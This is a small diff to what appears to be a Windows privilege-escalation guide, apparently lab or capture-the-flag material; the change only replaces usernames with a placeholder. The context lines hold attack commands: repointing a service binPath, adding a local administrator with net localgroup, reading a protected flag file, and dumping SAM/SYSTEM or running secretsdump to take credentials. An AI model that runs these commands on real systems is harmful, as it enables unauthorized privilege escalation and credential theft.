@@ -62,7 +62,7 @@ sc.exe config <svc> binPath= "\"C:\Program Files\Vendor\agent.exe\""
 ```
 
 Useful payloads (`<command>`): read a protected file
-(`type C:\Users\Administrator\Desktop\root.txt > C:\Users\<you>\out.txt`), add a local admin
+(`type C:\Users\<USER>\Desktop\root.txt > C:\Users\<USER>\out.txt`), add a local admin
 (`net localgroup Administrators <you> /add` - noisy, AV-flagged), drop an SSH key, or a reverse shell.
 For DA persistence, prefer reading NTDS via `reg save` of SAM/SYSTEM or a full `secretsdump`.
 
